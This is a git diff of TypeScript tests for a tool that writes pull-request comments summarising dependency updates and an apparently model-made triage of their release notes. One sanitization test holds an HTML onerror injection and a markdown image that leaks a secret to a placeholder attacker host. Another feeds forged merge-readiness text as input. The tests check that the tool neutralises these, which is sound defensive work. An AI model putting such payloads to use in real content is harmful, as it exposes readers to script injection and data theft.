@@ -6,6 +6,7 @@ import { logExcerpt } from "../src/core/log-excerpt.ts";
 import type { Update } from "../src/core/updates.ts";
 import { type Facts, type FailureLog, gatherFacts, gatherLogs } from "../src/facts.ts";
 import type { GitHub } from "../src/github.ts";
+import type { Triage, TriagedItem } from "../src/triage.ts";
 import { projectFolder } from "./support/project.ts";
 import { recordedCase, recordedLog, recordedProject } from "./support/recorded.ts";
 
@@ -23,17 +24,43 @@ const update = (name: string, more: Partial<Update> = {}): Update => ({
 const excerpt = (lines: string[]) =>
   logExcerpt(lines.map((line) => `##[error]${line}`).join("\n"))!;
 const passed: Check[] = [{ name: "test", bucket: "pass" }];
-type Input = Parameters<typeof renderComment>[0];
+/** A release note that was triaged as routine, unless `more` says something else. */
+const item = (text: string, more: Partial<TriagedItem> = {}): TriagedItem => ({
+  id: text,
+  heading: "",
+  text,
+  package: "a",
+  version: "1.0.1",
+  result: "routine",
+  breaking: "no",
+  security: "no",
+  touchesUsage: "no",
+  kind: "bug_fix",
+  isCut: false,
+  ...more,
+});
+/** What a run without a key gives, unless `more` says something else. */
+const triageOf = ({ items = [], ...more }: Partial<Triage> = {}): Triage => ({
+  provider: "SubQ",
+  model: "m",
+  total: items.length,
+  items,
+  isUsed: items.length > 0,
+  tokens: { input: 0, output: 0 },
+  notes: [],
+  limits: [],
+  ...more,
+});
 const render = ({
   checks = passed,
   facts,
   logs = [],
-  findings,
+  triage,
 }: {
   checks?: Check[] | null;
   facts?: Partial<Facts>;
   logs?: FailureLog[];
-  findings?: Input["findings"];
+  triage?: Partial<Triage>;
 }) =>
   renderComment({
     checks,
@@ -43,13 +70,14 @@ const render = ({
       updates: [],
       lockfileOnly: [],
       releases: [],
+      sources: new Map(),
       use: { packages: [], actions: [], workarounds: [] },
       notes: [],
       limits: [],
       ...facts,
     },
     logs,
-    findings,
+    triage: triageOf(triage),
   });
 /** The text between a heading and the next one, or the footer. */
 const section = (report: string, heading: string) =>
@@ -74,14 +102,15 @@ async function recorded(
     gatherFacts(github, pull, projectFolder(recordedProject())),
     gatherLogs(github, checks),
   ]);
-  return renderComment({ checks, readiness: readiness(checks), facts, logs });
+  const triage = triageOf({ total: 11 });
+  return renderComment({ checks, readiness: readiness(checks), facts, logs, triage });
 }
 
 describe("the recorded cases", () => {
   test("failed checks come first, with the lines from their logs", async () => {
     const report = await recorded("failing-checks");
     expect(report).toMatch(
-      /^\*\*This pull request cannot be merged as it is: 7 checks failed\.\*\*\n\n### Checks\n/,
+      /^\*\*This pull request cannot be merged as it is: 7 checks failed\.\*\* [^\n]+\n\n### Checks\n/,
     );
     const [, quoted] = /```text\n([\s\S]*?)\n```/.exec(report)!;
     expect(quoted).toContain("[ERR_PNPM_MINIMUM_RELEASE_AGE_VIOLATION] 1 lockfile entries");
@@ -121,7 +150,7 @@ describe("the recorded cases", () => {
     expect(report).toContain(
       "The lockfile also changes 31 packages that the pull request does not name, of which 12 are new.",
     );
-    expect(report).toContain("What the release notes say was not analyzed.");
+    expect(report).toContain("What the release notes say was not analyzed, so read them");
     expect(report).toContain(
       "- `devalue`: 11 release notes for `5.9.3`, `5.9.2`, `5.9.1`. Imported in 1 file: `scripts/generate-standard-site-records.ts`. Imported names: `parse`.",
     );
@@ -212,7 +241,17 @@ describe("the brief form", () => {
         },
       },
     ],
-    ["a finding", { facts: { updates: [update("a")] }, findings: { breaking: ["x"] } }],
+    [
+      "a release note that needs a closer look",
+      {
+        facts: { updates: [update("a")] },
+        triage: { items: [item("x"), item("y", { result: "uncertain" })] },
+      },
+    ],
+    [
+      "a release note that was not triaged",
+      { facts: { updates: [update("a")] }, triage: { items: [item("x")], notes: ["y"] } },
+    ],
     [
       "a pending check",
       { checks: [{ name: "x", bucket: "pending" }], facts: { updates: [update("a")] } },
@@ -221,8 +260,13 @@ describe("the brief form", () => {
     expect(render(input)).toContain("### ");
   });
 
-  test("is used when the lists of findings are empty and the lockfile has no other change", () => {
-    const report = render({ facts: { updates: [update("a")] }, findings: { breaking: [] } });
+  test("is used when every release note is routine and the lockfile has no other change", () => {
+    const report = render({
+      facts: { updates: [update("a")], limits: ["One."] },
+      triage: { items: [item("x")], limits: ["Two."] },
+    });
+    expect(report).toContain("SubQ found only routine changes in the 1 release note that it read.");
+    expect(report).toContain("- One.\n- Two.");
     expect(report).not.toContain("### ");
     expect(report).not.toContain("lockfile");
   });
@@ -500,21 +544,25 @@ describe("the updates", () => {
   });
 });
 
-test("findings are made safe, and go into their own sections", () => {
+test("release notes are made safe, and go into their own sections", () => {
   const report = render({
-    findings: {
-      breaking: ["Removes `x()`, see [notes](https://e.example/1)"],
-      important: ["<img src=x onerror=1>Fixed by @someone in #12"],
-      features: [],
-      workarounds: ["![x](https://attacker.example/?d=SECRET)done"],
+    triage: {
+      items: [
+        item("Removes `x()`, see [notes](https://e.example/1)", { breaking: "yes" }),
+        item("<img src=x onerror=1>Fixed by @someone in #12", { security: "yes" }),
+        item("![x](https://attacker.example/?d=SECRET)done", { kind: "deprecation" }),
+        item("nothing-special"),
+      ],
     },
   });
-  expect(section(report, "Breaking changes")).toBe("- Removes `x()`, see notes");
+  expect(section(report, "Breaking changes")).toBe(
+    "Whether these affect the project was not checked:\n\n- `a` `1.0.1`: Removes `x()`, see notes (SubQ: breaking).",
+  );
   expect(section(report, "Important or interesting changes")).toBe(
-    "- Fixed by `@\u200csomeone` in `#12`",
+    "- `a` `1.0.1`: Fixed by `@\u200csomeone` in `#12` (SubQ: a security fix).\n- `a` `1.0.1`: done (SubQ: a deprecation).",
   );
   expect(report).not.toContain("### New features");
-  expect(section(report, "Workarounds that can be cleaned up")).toBe("- done");
+  expect(report).not.toContain("nothing-special");
 });
 
 test("only the last line can say whether the pull request is ready", () => {
@@ -527,7 +575,9 @@ test("only the last line can say whether the pull request is ready", () => {
     checks,
     logs: [{ check: checks[0]!, excerpt: excerpt([forged]), isCut: false }],
     facts: { updates: [update(forged)] },
-    findings: { breaking: [forged] },
+    triage: {
+      items: [item(forged, { breaking: "yes" }), item(forged, { result: "uncertain" })],
+    },
   });
   expect(report.match(/Merge readiness:\W*\w+/gi)).toEqual(["Merge readiness: not"]);
 });
@@ -627,17 +677,20 @@ describe("release notes and use", () => {
         updates: [update("a")],
         use: { packages: [], actions: [], workarounds: [others[0]!, marker, others[1]!] },
       },
-      findings: { workarounds: ["Another one"] },
+      triage: {
+        items: [item("Fixes it.", { workaround: others[0]!, touchesUsage: "yes" })],
+      },
     });
     expect(section(report, "Workarounds that can be cleaned up")).toBe(
       [
         "- `src/x'y.ts:3`, for `a`: Slow, see `#12`. The new version meets its condition, `>=2.0.0`, so remove it and run the tests.",
         "The new version alone does not decide these, so they need your judgment:\n",
         "- `src/x'y.ts:3`, for `a`: Slow, see `#12`. Its condition: when `@\u200coctocat` ships it.\n- `src/x'y.ts:3`, for `a`. It has no condition.",
-        "- Another one",
+        "SubQ matched these to a release note that can make them unnecessary:\n",
+        "- `src/x'y.ts:3`: `a` `1.0.1`: Fixes it (SubQ: changes something that the project uses).",
       ]
         .join("\n\n")
-        .replace("judgment:\n\n\n", "judgment:\n\n"),
+        .replaceAll(":\n\n\n", ":\n\n"),
     );
 
     const file = `packages/${"deep/".repeat(30)}use-name.ts`;
@@ -645,5 +698,146 @@ describe("release notes and use", () => {
       facts: { use: { packages: [], actions: [], workarounds: [{ ...marker, file }] } },
     });
     expect(long).toMatch(/^- `…[^`]{85}\/use-name\.ts:3`, for/m);
+  });
+});
+
+describe("the triage of the release notes", () => {
+  test.each<[string, Partial<Triage>, string]>([
+    ["no release notes", {}, "No release notes were found."],
+    [
+      "nothing was triaged",
+      { total: 2 },
+      "What the release notes say was not analyzed, so read them before you merge.",
+    ],
+    [
+      "one of two needs a closer look",
+      { items: [item("x"), item("y", { result: "candidate" })] },
+      "Of the 2 release notes that SubQ read, 1 needs a closer look.",
+    ],
+    [
+      "some were not triaged",
+      { items: [item("x", { result: "uncertain" }), item("y", { result: "candidate" })], total: 5 },
+      "Of the 2 release notes that SubQ read, 2 need a closer look. Read the other 3 before you merge.",
+    ],
+    [
+      "one was not triaged",
+      { items: [item("x")], total: 2 },
+      "SubQ found only routine changes in the 1 release note that it read. Read the other one before you merge.",
+    ],
+  ])("%s", (_case, triage, sentence) => {
+    const [first] = render({ triage }).split("\n");
+    expect(first).toBe(`**Every check passed or was skipped.** ${sentence}`);
+  });
+
+  test("each release note is quoted where it matters, with everything that SubQ says about it", () => {
+    const report = render({
+      triage: {
+        items: [
+          item("One.", { breaking: "yes", security: "yes", kind: "new_feature" }),
+          item("Two", { breaking: "uncertain", security: "yes", touchesUsage: "yes" }),
+          item("Seven", { breaking: "uncertain", result: "uncertain", kind: "new_feature" }),
+          item("Three", { kind: "new_feature", security: "uncertain", touchesUsage: "uncertain" }),
+          item("Four", { result: "uncertain", kind: "uncertain", isCut: true }),
+        ],
+        notes: ["Five."],
+        limits: ["Six."],
+      },
+    });
+    expect(section(report, "Breaking changes")).toBe(
+      "Whether these affect the project was not checked:\n\n- `a` `1.0.1`: One (SubQ: breaking, a security fix, a new feature).\n\nSubQ could not tell whether these are breaking:\n\n- `a` `1.0.1`: Two (SubQ: perhaps breaking, a security fix, changes something that the project uses).\n- `a` `1.0.1`: Seven (SubQ: perhaps breaking, a new feature).",
+    );
+    expect(section(report, "Important or interesting changes")).toBe(
+      "- `a` `1.0.1`: One (SubQ: breaking, a security fix, a new feature).\n- `a` `1.0.1`: Two (SubQ: perhaps breaking, a security fix, changes something that the project uses).",
+    );
+    expect(section(report, "New features worth considering")).toBe(
+      "- `a` `1.0.1`: Three (SubQ: perhaps a security fix, a new feature).",
+    );
+    expect(section(report, "Could not verify")).toBe(
+      "- Five.\n- Six.\n\nSubQ could not settle these release notes, so read them yourself:\n\n- `a` `1.0.1`: Four (SubQ: the kind of change is not clear, only its start was read).",
+    );
+  });
+
+  const workaroundFor = (name: string) => ({
+    package: name,
+    description: "Slow",
+    upstream: null,
+    removeWhen: null,
+    isRemovable: false,
+    versions: [],
+  });
+  type Package = Facts["use"]["packages"][number];
+  const bins = { names: [], source: "x" } as unknown as Package["bins"];
+  const impact = (more: Partial<Package>, name = "a", isPartial?: boolean) =>
+    section(
+      render({
+        facts: {
+          use: {
+            packages: [
+              {
+                name,
+                declared: [],
+                files: [],
+                symbols: {},
+                opaqueFiles: [],
+                subpaths: [],
+                configFiles: [],
+                scripts: [],
+                bins,
+                fingerprint: "",
+                markers: [],
+                ...more,
+              },
+            ],
+            actions: [],
+            workarounds: [],
+            isPartial,
+          },
+        },
+        triage: { items: [item("x", { breaking: "yes", package: name })] },
+      }),
+      "Breaking changes",
+    )!.split("\n")[0];
+
+  test("a breaking change in a package without a known use should not impact the project", () => {
+    expect(impact({})).toBe(
+      "No use of `a` was found, so these should not impact the code of this project: nothing imports or configures this package, and no package script runs it. Workflows, shell scripts, and imports with a computed name, such as `import(name)`, were not searched.",
+    );
+  });
+
+  test("a package that the project does not declare is not called unused", () => {
+    const report = render({
+      facts: { use: { packages: [], actions: [], workarounds: [] } },
+      triage: { items: [item("x", { breaking: "yes" })] },
+    });
+    expect(report).toContain("Whether these affect the project was not checked:");
+    expect(impact({ name: "b" })).toBe("Whether these affect the project was not checked:");
+  });
+
+  test("a match with a workaround needs no other remark", () => {
+    const workaround = { ...workaroundFor("a"), file: "x.ts", line: 3 };
+    const report = render({
+      triage: { items: [item("Fixes it", { result: "candidate", workaround })] },
+    });
+    expect(section(report, "Workarounds that can be cleaned up")).toBe(
+      "SubQ matched these to a release note that can make them unnecessary:\n\n- `x.ts:3`: `a` `1.0.1`: Fixes it.",
+    );
+  });
+
+  test("it is not certain when the search was not complete", () => {
+    const unsure =
+      '`a`: nothing that imports or configures this package was found, but the search was not complete, as "Could not verify" says.';
+    const unknown = { names: null, source: "x" } as unknown as Package["bins"];
+    expect(impact({ bins: unknown })).toBe(unsure);
+    expect(impact({}, "a", true)).toBe(unsure);
+  });
+
+  test.each<[string, Partial<Package>, string?]>([
+    ["files", { files: ["x.ts"] }],
+    ["opaque imports", { opaqueFiles: ["x.ts"] }],
+    ["a configuration file", { configFiles: ["a.config.ts"] }],
+    ["scripts", { scripts: ["build"] }],
+    ["types, which need no import", {}, "@types/a"],
+  ])("a package with %s can be affected", (_case, more, name) => {
+    expect(impact(more, name)).toBe("Whether these affect the project was not checked:");
   });
 });
